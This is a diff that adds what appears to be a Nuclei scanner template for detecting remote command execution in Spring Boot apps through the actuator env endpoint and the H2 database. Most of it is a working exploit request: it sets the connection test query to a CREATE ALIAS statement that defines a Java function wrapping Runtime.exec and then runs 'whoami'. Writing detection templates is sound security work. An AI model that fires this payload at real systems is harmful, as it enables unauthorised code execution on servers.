@@ -1,0 +1,25 @@
+id: springboot-h2-db-rce
+info:
+  name: Spring Boot H2 Database - Remote Command Execution
+  severity: critical
+  tags:
+  - springboot
+  - rce
+  - jolokia
+  - vuln
+requests:
+- raw:
+  - "POST /actuator/env HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\n  \"name\":\"spring.datasource.hikari.connection-test-query\"\
+    ,\n  \"value\":\"CREATE ALIAS EXEC AS CONCAT('String shellexec(String cmd) throws java.io.IOException { java.util.Scanner\
+    \ s = new',' java.util.Scanner(Runtime.getRun','time().exec(cmd).getInputStream()); if (s.hasNext()) {return s.next();}\
+    \ throw new IllegalArgumentException(); }');CALL EXEC('whoami');\"\n}\n"
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '"spring.datasource.hikari.connection-test-query":"CREATE ALIAS EXEC AS CONCAT'
